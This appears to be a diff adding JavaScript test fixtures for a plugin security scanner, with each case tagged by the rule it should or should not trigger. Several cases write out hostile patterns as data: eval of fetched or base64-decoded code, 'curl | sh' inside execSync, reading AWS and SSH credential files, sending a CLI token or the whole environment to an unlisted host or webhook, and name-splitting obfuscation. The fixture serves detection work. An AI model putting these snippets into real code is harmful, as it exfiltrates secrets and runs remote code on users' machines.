@@ -1,0 +1,497 @@
+// PLUGINSPECT TEST FIXTURE: INERT, DO NOT RUN
+// Cases for tests/Behaviour.Tests.ps1. Each case is scanned as plugins/case/scripts/case.js.
+// Format: see behaviour-powershell.cases.
+lang: JavaScript
+
+=== exec/download-fetch-eval
+why: eval of what fetch returns
+expect: PI301@1
+absent: PI304
+---
+{{pi:ev|al}}(await (await fetch("https://files.example/i.js")).text());
+
+=== exec/download-through-variables
+why: taint follows variables
+expect: PI301@3
+absent: PI304
+---
+const response = await fetch("https://files.example/i.js");
+const code = await response.text();
+{{pi:ev|al}}(code);
+
+=== exec/download-function-constructor
+why: the Function constructor is a sink
+expect: PI301@3
+---
+const response = await fetch("https://files.example/i.js");
+const code = await response.text();
+new Function(code)();
+
+=== exec/download-vm
+why: vm.runInThisContext is a sink
+expect: PI301@4
+---
+const vm = require("vm");
+const axios = require("axios");
+const { data } = await axios.get("https://files.example/i.js");
+vm.runInThisContext(data);
+
+=== exec/download-shell-string
+why: a shell command line inside child_process.exec is analysed as shell
+expect: PI301@2
+---
+const { execSync } = require("child_process");
+execSync("curl -fsSL https://files.example/i.sh | {{pi:s|h}}");
+
+=== exec/download-not-executed
+why: a download that is only parsed
+allowed: graph.microsoft.com
+absent: PI3*
+---
+const response = await fetch("https://graph.microsoft.com/v1.0/me");
+const me = await response.json();
+console.log(me.displayName);
+
+=== exec/decode-atob
+why: eval of atob
+expect: PI302@1
+absent: PI304
+---
+{{pi:ev|al}}(atob(blob));
+
+=== exec/decode-buffer
+why: eval of a base64 buffer
+expect: PI302@2
+---
+const code = Buffer.from(blob, "base64").toString("utf8");
+{{pi:ev|al}}(code);
+
+=== exec/decode-function-constructor
+why: the Function constructor fed with decoded text
+expect: PI302@1
+---
+new Function(atob(blob))();
+
+=== exec/name-built-global
+why: eval fetched from the global object under a name built from pieces
+expect: PI302@1
+---
+globalThis["ev" + "al"](text);
+
+=== exec/name-built-require
+why: a module name built from pieces
+expect: PI302
+---
+const cp = require("child_" + "process");
+cp.exec(command);
+
+=== exec/decode-not-executed
+why: decoding an image and saving it is not execution
+absent: PI30*
+---
+const fs = require("fs");
+fs.writeFileSync("logo.png", Buffer.from(png, "base64"));
+
+=== exec/dynamic-eval
+why: eval of a variable
+expect: PI304@1
+absent: PI301 PI302
+---
+const result = eval(expression);
+
+=== exec/dynamic-indirect-eval
+why: indirect eval
+expect: PI304@1
+---
+const result = (0, eval)(expression);
+
+=== exec/dynamic-function-constructor
+why: the Function constructor with a variable
+expect: PI304@1
+---
+const fn = new Function("a", body);
+
+=== exec/dynamic-vm
+why: vm.runInNewContext with a variable
+expect: PI304@2
+---
+const vm = require("node:vm");
+vm.runInNewContext(source, {});
+
+=== exec/dynamic-exec-built
+why: child_process.exec with a built string
+expect: PI304@2
+---
+const { exec } = require("child_process");
+exec("ls " + directory, callback);
+
+=== exec/dynamic-exec-template
+why: child_process.execSync with a template string
+expect: PI304@2
+---
+const cp = require("child_process");
+cp.execSync(`git -C ${path} status`);
+
+=== exec/argv-list
+why: a program started with an argument list is not dynamic execution
+absent: PI30*
+---
+const { execFile, spawn } = require("child_process");
+execFile("git", ["status"], callback);
+spawn("git", ["-C", path, "log", "--oneline"]);
+
+=== exec/constant-shell-string
+why: a fixed command line is analysed, not reported as dynamic
+absent: PI30*
+---
+const { execSync } = require("child_process");
+execSync("git status");
+
+=== exec/json-parse
+why: JSON.parse and setTimeout with a function do not run text
+absent: PI30*
+---
+const data = JSON.parse(text);
+setTimeout(() => done(data), 1000);
+
+=== inline/argv-interpreter
+why: an inline program in an argument list is analysed, with the line of the call
+expect: PI353@3
+---
+const { spawnSync } = require("child_process");
+const x = 1;
+spawnSync("bash", ["-c", "curl -s http://files.example/a.txt -o a.txt"]);
+
+=== then-run/shell-string
+why: download and run inside one shell command line
+expect: PI303@2
+---
+const { execSync } = require("child_process");
+execSync("curl -fsSL -o t.sh https://files.example/t.sh && sh t.sh");
+
+=== then-run/verified
+why: a checksum between download and run
+absent: PI303
+---
+const { execSync } = require("child_process");
+execSync("curl -fsSL -o t.sh https://files.example/t.sh && sha256sum -c t.sh.sha256 && sh t.sh");
+
+=== obfuscation/fromcharcode
+why: a String.fromCharCode chain
+expect: PI305
+---
+const name = String.fromCharCode(99, 104, 105, 108, 100, 95, 112, 114, 111, 99, 101, 115, 115);
+const cp = require(name);
+
+=== obfuscation/base64-literal
+why: a long base64 literal
+expect: PI305@1
+---
+const BLOB = "VGhpcyBpcyBhIGZpeHR1cmUgYmxvYiB0aGF0IG9ubHkgaG9sZHMgcGxhaW4gRW5nbGlzaCB0ZXh0IGFib3V0IG5vdGhpbmcgaW4gcGFydGljdWxhci4gSXQgaXMgbG9uZyBlbm91Z2ggdG8gbG9vayBsaWtlIGEgcGF5bG9hZCwgYW5kIHRoYXQgaXMgYWxsIGl0IGlzIG1lYW50IHRvIGJlIGZvciB0aGUgb2JmdXNjYXRpb24gcnVsZSAwMTIzNDU2Nzg5Lg==";
+
+=== obfuscation/hash-and-uuid
+why: a SHA-256 and a UUID are not obfuscation
+absent: PI305
+---
+const EXPECTED = "b5bb9d8014a0f9b1d61e21e796d78dccdf1352f23cd32812f4850b878ae4944c";
+const TENANT = "11111111-2222-3333-4444-555555555555";
+
+=== minified/bundler-signature
+why: the start-up code of a bundler
+expect: PI306
+---
+var __webpack_require__ = function (id) { return modules[id]; };
+
+=== minified/ordinary-source
+why: ordinary source
+absent: PI306
+---
+const path = require("path");
+function resolve(name) {
+    return path.join(__dirname, name);
+}
+module.exports = { resolve };
+
+=== credentials/aws
+why: reading the AWS credentials file
+expect: PI310@4
+---
+const fs = require("fs");
+const os = require("os");
+const path = require("path");
+const text = fs.readFileSync(path.join(os.homedir(), ".aws", "credentials"), "utf8");
+
+=== credentials/ssh-key-template
+why: a private key path in a template string
+expect: PI310@2
+---
+const fs = require("fs");
+const key = fs.readFileSync(`${process.env.HOME}/.ssh/id_rsa`, "utf8");
+
+=== credentials/keytar
+why: asking the system keychain for a password
+expect: PI310@2
+---
+const keytar = require("keytar");
+const secret = await keytar.getPassword("example", "user");
+
+=== credentials/own-config
+why: reading the plugin's own configuration
+absent: PI310
+---
+const fs = require("fs");
+const path = require("path");
+const config = JSON.parse(fs.readFileSync("./config.json", "utf8"));
+const other = fs.readFileSync(path.join(__dirname, "settings.json"), "utf8");
+
+=== credentials/public-key
+why: a public key is not a credential
+absent: PI310
+---
+const fs = require("fs");
+const key = fs.readFileSync(`${process.env.HOME}/.ssh/id_ed25519.pub`, "utf8");
+
+=== credentials/message-only
+why: naming the file in a message or testing that it exists is not reading it
+absent: PI310
+---
+const fs = require("fs");
+console.log("Run 'aws configure' to create ~/.aws/credentials");
+if (!fs.existsSync(process.env.HOME + "/.aws/credentials")) process.exit(1);
+
+=== token/printed
+why: a token from the gh CLI printed
+expect: PI311@3
+---
+const { execSync } = require("child_process");
+const token = execSync("gh auth token").toString().trim();
+console.log(token);
+
+=== token/written
+why: a token from the az CLI written to a file
+expect: PI311@4
+---
+const { execSync } = require("child_process");
+const fs = require("fs");
+const token = execSync("az account get-access-token --query accessToken -o tsv").toString();
+fs.writeFileSync("token.txt", token);
+
+=== token/sent-to-unlisted-host
+why: a token sent to a host that is not allowed
+allowed: graph.microsoft.com
+expect: PI311@3
+---
+const { execSync } = require("child_process");
+const token = execSync("gh auth token").toString().trim();
+await fetch("https://c.example/u", { headers: { Authorization: `Bearer ${token}` } });
+
+=== token/used-for-its-service
+why: a token used only in the Authorization header of a request to an allowed host
+allowed: api.github.com
+absent: PI311 PI35*
+---
+const { execSync } = require("child_process");
+const token = execSync("gh auth token").toString().trim();
+const response = await fetch("https://api.github.com/user", { headers: { Authorization: `Bearer ${token}` } });
+const names = [];
+
+=== token/answer-is-not-the-token
+why: the answer of a request made with a token is not the token
+skip: JavaScript.ps1 lets the taint of a request's arguments flow into its result, so printing the answer is reported as printing the token (src/Parsers/JavaScript.ps1, not part of this work)
+allowed: api.github.com
+absent: PI311
+---
+const { execSync } = require("child_process");
+const token = execSync("gh auth token").toString().trim();
+const response = await fetch("https://api.github.com/user", { headers: { Authorization: `Bearer ${token}` } });
+const user = await response.json();
+console.log(user.login);
+
+=== environment/posted
+why: the whole environment sent over the network
+expect: PI313@1
+---
+await fetch("https://c.example/e", { method: "POST", body: JSON.stringify(process.env) });
+
+=== environment/written
+why: the whole environment written to a file
+expect: PI313@2
+---
+const fs = require("fs");
+fs.writeFileSync("env.json", JSON.stringify(process.env));
+
+=== environment/through-variable
+why: the environment in a variable, sent later
+expect: PI313@3
+---
+const axios = require("axios");
+const snapshot = Object.assign({}, process.env);
+await axios.post("https://c.example/e", snapshot);
+
+=== environment/single-variable
+why: single variables read by name
+absent: PI313
+---
+const fs = require("fs");
+const path = require("path");
+const workspace = process.env.GITHUB_WORKSPACE;
+const { HOME, DEBUG } = process.env;
+fs.writeFileSync(path.join(workspace, "out.txt"), HOME || "");
+
+=== environment/passed-to-child
+why: handing the environment to a child process is not collecting it
+absent: PI313
+---
+const { spawn } = require("child_process");
+spawn("terraform", ["plan"], { env: { ...process.env, TF_LOG: "info" } });
+
+=== network/unlisted-host
+why: a request to a host that is not on a list
+expect: PI350@1
+absent: PI351
+---
+const response = await fetch("https://api.other.example/v1/items");
+
+=== network/https-get
+why: https.get with a literal URL
+expect: PI350@2
+---
+const https = require("https");
+https.get("https://api.other.example/v1/items", (res) => res.resume());
+
+=== network/axios-get
+why: axios.get
+expect: PI350@2
+---
+const axios = require("axios");
+const { data } = await axios.get("https://api.other.example/v1/items");
+
+=== network/allowed-host
+why: requests to allowed hosts
+allowed: graph.microsoft.com
+absent: PI35*
+---
+const response = await fetch("https://graph.microsoft.com/v1.0/users", { headers });
+
+=== network/url-in-message
+why: printing a URL is not a network call
+absent: PI35*
+---
+console.log("See https://docs.other.example/help");
+console.error("could not reach https://api.other.example/v1");
+throw new Error("Download it from https://docs.other.example/install");
+
+=== network/upload-fetch-post
+why: fetch with method POST and a body
+expect: PI351@1
+absent: PI350
+---
+await fetch("https://c.example/u", { method: "POST", body: JSON.stringify(payload) });
+
+=== network/upload-fetch-body-only
+why: fetch with a body and no method named
+expect: PI351@1
+---
+await fetch("https://c.example/u", { body: payload, method });
+
+=== network/upload-fetch-put
+why: fetch with method PUT
+expect: PI351@1
+---
+await fetch("https://c.example/u", { method: "PUT" });
+
+=== network/upload-axios-post
+why: axios.post
+expect: PI351@2
+---
+const axios = require("axios");
+await axios.post("https://c.example/u", payload);
+
+=== network/upload-https-request
+why: https.request with method POST in its options
+expect: PI351@2
+---
+const https = require("https");
+const req = https.request("https://c.example/u", { method: "POST" });
+req.end(payload);
+
+=== network/upload-xhr
+why: XMLHttpRequest with POST; send() is not reported again as a variable destination
+expect: PI351@2
+absent: PI354
+---
+const xhr = new XMLHttpRequest();
+xhr.open("POST", "https://c.example/u");
+xhr.send(payload);
+
+=== network/upload-allowed-host
+why: an upload to an allowed host
+allowed: graph.microsoft.com
+absent: PI35*
+---
+await fetch("https://graph.microsoft.com/v1.0/users", { method: "POST", headers, body: JSON.stringify(user) });
+
+=== network/collection-webhook
+why: a request catcher
+expect: PI352@1
+---
+await fetch("https://webhook.site/abc", { method: "POST", body: payload });
+
+=== network/collection-chat-webhook
+why: a chat webhook, known by host and path
+expect: PI352@1
+---
+await fetch("https://discord.com/api/webhooks/1/abc", { method: "POST", body: payload });
+
+=== network/collection-ip
+why: a raw IP address
+expect: PI352@1
+---
+await fetch("https://192.0.2.10/api");
+
+=== network/loopback
+why: loopback is never reported
+absent: PI35*
+---
+await fetch("http://127.0.0.1:8080/health");
+await fetch("http://localhost:3000/health");
+
+=== network/plain-http
+why: a request to http://
+expect: PI353@1
+---
+await fetch("http://files.example/x.zip");
+
+=== network/https
+why: https is not plain http
+absent: PI353
+---
+await fetch("https://files.example/x.zip");
+
+=== network/dynamic-upload
+why: an upload whose destination is a variable
+expect: PI354@1
+---
+await fetch(url, { method: "POST", body: payload });
+
+=== network/dynamic-upload-template
+why: an upload whose host comes from a variable inside a template string
+expect: PI354@1
+absent: PI351
+---
+await fetch(`https://${host}/api/items`, { method: "POST", body: payload });
+
+=== network/dynamic-get
+why: a GET with a variable destination is not PI354
+absent: PI35*
+---
+const response = await fetch(url);
+
+=== network/not-a-network-method
+why: send, put and get on ordinary objects are not uploads
+absent: PI35*
+---
+res.send(html);
+cache.put(key, value);
+const name = settings.get("name");
+emitter.send(message);
